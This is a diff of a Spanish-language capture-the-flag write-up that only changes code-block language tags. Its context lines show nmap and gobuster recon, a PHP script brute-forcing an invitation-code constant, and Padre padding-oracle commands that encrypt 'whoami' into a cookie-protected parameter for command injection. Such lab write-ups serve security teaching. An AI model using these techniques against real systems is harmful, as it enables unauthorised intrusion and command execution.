@@ -22,7 +22,7 @@ Es una máquina de dificultad media en la que se necesitará usar encriptación 
 
 Empiezo haciendo un ping a la máquina para así saber el SO vía el TTL.
 
-```
+```bash
 ping -c 1 <vmip>   
 64 bytes from <vmip>: icmp_seq=1 ttl=62 time=29.4 ms
 ```
@@ -31,7 +31,7 @@ Con esto sé que es una máquina Linux.
 
 Sigo con nmap escaneando los puertos.
 
-```
+```text
 nmap -sVC -p- --min-rate 5000  <vmip>  -oG nmap
 
 PORT     STATE SERVICE VERSION
@@ -53,7 +53,7 @@ Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 
 Puertos encontrados:
 
-```
+```text
 SSH/22
 Apache/1337
 ```
@@ -68,7 +68,7 @@ Empiezo con gobuster en busca de subdirectorios.
 
 `gobuster dir -u http://<vmip> -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt`
 
-```
+```text
 ===============================================================
 Gobuster v3.8.2
 by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
@@ -102,7 +102,7 @@ Después del escaneo de gobuster encuentro un subdirectorio interesante.
 
 Dentro del subdirectorio logs hay un archivo llamado `app.log` y dentro nos encontramos un registro sobre unos usuarios creados.
 
-```
+```text
 2025-01-23 14:32:56 - User POST to /index.php (Login attempt)
 2025-01-23 14:33:01 - User POST to /index.php (Login attempt)
 2025-01-23 14:33:05 - User GET /index.php (Login page access)
@@ -128,7 +128,7 @@ Al entrar veo que hay código ofuscado así que procedo a desofuscarlo.
 
 El código una vez desofuscado nos da esto.
 
-```
+```js
 function b(c, d) {
   const e = a();
   return b = function (f, g) {
@@ -169,7 +169,7 @@ Empecé usando el código con el usuario `hello@fake.thm` y no funcionó, pero a
 
 Una vez dentro sale un endpoint del API y explica cómo se crean los códigos de invitación para los emails de los usuarios.
 
-```
+```php
 // Token generation example
 function calculate_seed_value($email, $constant_value) {
     $email_length = strlen($email);
@@ -192,7 +192,7 @@ Al ver esto se puede ver que a la hora de crear el código de invitación no lo 
 
 Ya que tengo ya la dirección de email de `hello@fake.thm`, con php hice un código que automatiza la búsqueda de la constante y calcula el código de la invitación.
 
-```
+```php
 <?php
 function calculate_seed_value($email, $constant_value) {
     $email_length = strlen($email);
@@ -256,7 +256,7 @@ Al ver el código de error de que el padding no es correcto, veo que puede ser v
 
 Para llevarlo a cabo usé la tool Padre. 
 
-```
+```bash
 ./padre-linux-amd64 -u 'http://<vmip>:1337/dashboard.php?date=$' -cookie 'PHPSESSID=ojgp17s833j9076vf18a6rmglq; role=d057af5933d8acebfe290fe2bbd540e08a2a81a22eff55969a89a7dbe84fb98cd6cbda066ed79220eba70afb9b3d4e0d' 'hLEg1/fpfI5yHsHwsH3JEdBgntmMRZ581fzFkxpNJnk='
 ```
 
@@ -266,7 +266,7 @@ Y después de un rato conseguimos el mensaje para poder modificarlo.
 
 Después de modificar el texto lo vuelvo a encriptar con padre y lo mando.
 
-```
+```bash
 ./padre-linux-amd64 -u 'http://<vmip>:1337/dashboard.php?date=$' -cookie 'PHPSESSID=ojgp17s833j9076vf18a6rmglq; role=d057af5933d8acebfe290fe2bbd540e08a2a81a22eff55969a89a7dbe84fb98cd6cbda066ed79220eba70afb9b3d4e0d' -enc 'whoami'
 ```
 
